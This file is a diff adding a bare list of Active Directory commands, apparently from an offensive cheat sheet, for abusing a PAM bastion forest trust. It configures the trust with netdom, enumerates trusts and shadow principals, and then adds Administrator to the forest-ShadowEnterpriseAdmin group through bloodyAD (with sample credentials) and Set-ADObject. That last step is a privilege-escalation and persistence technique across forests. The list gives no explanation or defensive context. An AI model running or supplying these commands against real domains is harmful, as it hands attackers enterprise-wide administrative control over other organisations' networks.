@@ -1,0 +1,11 @@
+netdom trust lab.local /domain:bastion.local /ForestTransitive:Yes
+netdom trust lab.local /domain:bastion.local /EnableSIDHistory:Yes
+netdom trust lab.local /domain:bastion.local /EnablePIMTrust:Yes
+netdom trust lab.local /domain:bastion.local /Quarantine:No
+netdom trust bastion.local /domain:lab.local /ForestTransitive:Yes
+Import ADModule
+Get-ADTrust -Filter {(ForestTransitive -eq $True) -and (SIDFilteringQuarantined -eq $False)}
+Get-ADObject -SearchBase ("CN=Shadow Principal Configuration,CN=Services," + (Get-ADRootDSE).configurationNamingContext) -Filter * -Properties * | select Name,member,msDS-ShadowPrincipalSid | fl
+Get-ADTrust -Filter {(ForestTransitive -eq $True)}
+bloodyAD --host 10.1.0.4 -u john.doe -p 'Password123!' -d bloody add groupMember 'CN=forest-ShadowEnterpriseAdmin,CN=Shadow Principal Configuration,CN=Services,CN=Configuration,DC=domain,DC=local' Administrator
+Set-ADObject -Identity "CN=forest-ShadowEnterpriseAdmin,CN=Shadow Principal Configuration,CN=Services,CN=Configuration,DC=domain,DC=local" -Add @{'member'="CN=Administrator,CN=Users,DC=domain,DC=local"}
